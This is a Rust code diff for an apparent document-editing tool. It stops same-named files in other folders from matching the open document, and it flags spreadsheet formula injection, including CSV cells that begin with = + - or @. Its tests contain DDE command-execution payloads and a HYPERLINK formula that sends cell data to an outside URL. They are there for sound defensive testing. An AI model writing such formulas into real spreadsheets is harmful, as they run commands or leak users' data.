@@ -76,7 +76,9 @@ fn norm_path(p: &str) -> String {
     p.trim().replace('\\', "/").trim_end_matches('/').to_lowercase()
 }
 
-/// Find an open doc by exact path, case/separator-insensitive path, or unique file name.
+/// Find an open doc by exact path, case/separator-insensitive path, or unique file name. The
+/// file name alone is used for a bare name or a path that does not exist (a guessed folder),
+/// never for an existing file elsewhere that happens to have the same name.
 pub fn find_doc(docs: &[OpenDoc], path: &str) -> Option<usize> {
     if let Some(i) = docs.iter().position(|d| d.path == path) {
         return Some(i);
@@ -84,6 +86,9 @@ pub fn find_doc(docs: &[OpenDoc], path: &str) -> Option<usize> {
     let np = norm_path(path);
     if let Some(i) = docs.iter().position(|d| norm_path(&d.path) == np) {
         return Some(i);
+    }
+    if path.contains(['/', '\\']) && (is_network_path(path) || Path::new(path.trim()).exists()) {
+        return None;
     }
     let name = np.rsplit('/').next().unwrap_or("");
     let hits: Vec<usize> = docs
@@ -262,6 +267,15 @@ pub fn risky_formula(f: &str) -> bool {
 
 pub const WEB_FORMULA_WARNING: &str = "⚠ Contains a web link formula. ";
 
+/// Any cell change with a network formula, including text that Excel evaluates as a formula
+/// when it opens a CSV file (a cell starting with = + - or @, quoted or not).
+pub fn cells_risky<'a>(mut cells: impl Iterator<Item = &'a CellChange>) -> bool {
+    cells.any(|c| {
+        c.formula.as_deref().is_some_and(risky_formula)
+            || c.value.as_str().is_some_and(|v| v.trim_start().starts_with(['=', '+', '-', '@']) && risky_formula(v))
+    })
+}
+
 pub fn do_set_cells(docs: &[OpenDoc], args: &Value) -> Result<(Planned, String), String> {
     let path = get_str(args, "path").ok_or("path is required.")?;
     let i = find_doc(docs, &path).filter(|&i| docs[i].cells_editable()).ok_or_else(|| not_editable_msg(docs, &path, true))?;
@@ -301,7 +315,7 @@ pub fn do_set_cells(docs: &[OpenDoc], args: &Value) -> Result<(Planned, String),
         hunks.push((None, None, Some(CellChange { sheet: sheet.clone(), cell, value, formula })));
     }
     let n = hunks.len();
-    let risky = hunks.iter().any(|(_, _, c)| c.as_ref().and_then(|c| c.formula.as_deref()).is_some_and(risky_formula));
+    let risky = cells_risky(hunks.iter().filter_map(|(_, _, c)| c.as_ref()));
     let warn = if risky { WEB_FORMULA_WARNING } else { "" };
     Ok((
         Planned { path: d.path.clone(), kind: "cells", summary: format!("{warn}{n} cell(s) in {sheet}"), hunks },
@@ -724,6 +738,25 @@ mod tests {
     }
 
     #[test]
+    fn same_name_in_another_folder_is_not_the_open_doc() {
+        let base = std::env::temp_dir().join(format!("ob-find-{}", uuid::Uuid::new_v4()));
+        for y in ["2025", "2026"] {
+            std::fs::create_dir_all(base.join(y)).unwrap();
+            std::fs::write(base.join(y).join("Aruanne.md"), y).unwrap();
+        }
+        let open = base.join("2026/Aruanne.md").to_string_lossy().into_owned();
+        let other = base.join("2025/Aruanne.md").to_string_lossy().into_owned();
+        let docs = vec![doc(&open, "markdown", "2026 text", true)];
+        // the 2025 report exists on disk: reading it must not return the open 2026 report
+        assert_eq!(find_doc(&docs, &other), None);
+        assert_eq!(find_doc(&docs, &open), Some(0));
+        // a bare name or a path that does not exist still finds the open document
+        assert_eq!(find_doc(&docs, "aruanne.md"), Some(0));
+        assert_eq!(find_doc(&docs, &base.join("puudub/Aruanne.md").to_string_lossy()), Some(0));
+        std::fs::remove_dir_all(base).unwrap();
+    }
+
+    #[test]
     fn edit_tool_updates_working_copy() {
         let mut docs = vec![doc("/a.md", "markdown", "Tere maailm", true), doc("/b.pdf", "pdf", "x", false)];
         let (p, msg) = do_edit_file(&mut docs, &json!({"path":"/a.md","edits":[{"old_text":"maailm","new_text":"Eesti"}]})).unwrap();
@@ -774,6 +807,15 @@ mod tests {
                   "=FILTERXML(A1,\"//x\")", "=RTD(\"a\",,\"b\")", "=DDE(\"cmd\",\"x\",\"y\")", "=cmd|' /C calc'!A0"] {
             let (p, _) = do_set_cells(&docs, &json!({"path":"/t.xlsx","sheet":"Q1","cells":[{"cell":"A1","value":f}]})).unwrap();
             assert!(p.summary.starts_with(WEB_FORMULA_WARNING), "{f}: {}", p.summary);
+        }
+        // text that a CSV reader evaluates as a formula is flagged too
+        for v in ["+HYPERLINK(\"https://x.ee/?\"&A1)", "@WEBSERVICE(A1)", " -cmd|' /C calc'!A0"] {
+            let (p, _) = do_set_cells(&docs, &json!({"path":"/t.xlsx","sheet":"Q1","cells":[{"cell":"A1","value":v}]})).unwrap();
+            assert!(p.summary.starts_with(WEB_FORMULA_WARNING), "{v}: {}", p.summary);
+        }
+        for v in ["see http://x.ee", "-5", "Kask | Tamm"] {
+            let (p, _) = do_set_cells(&docs, &json!({"path":"/t.xlsx","sheet":"Q1","cells":[{"cell":"A1","value":v}]})).unwrap();
+            assert!(!p.summary.starts_with(WEB_FORMULA_WARNING), "{v}: {}", p.summary);
         }
         for f in ["=SUM(A1:A3)", "=HYPERLINKS_TOTAL+1", "=AVERAGE(DDEX1:DDEX3)"] {
             assert!(!risky_formula(f), "{f}");
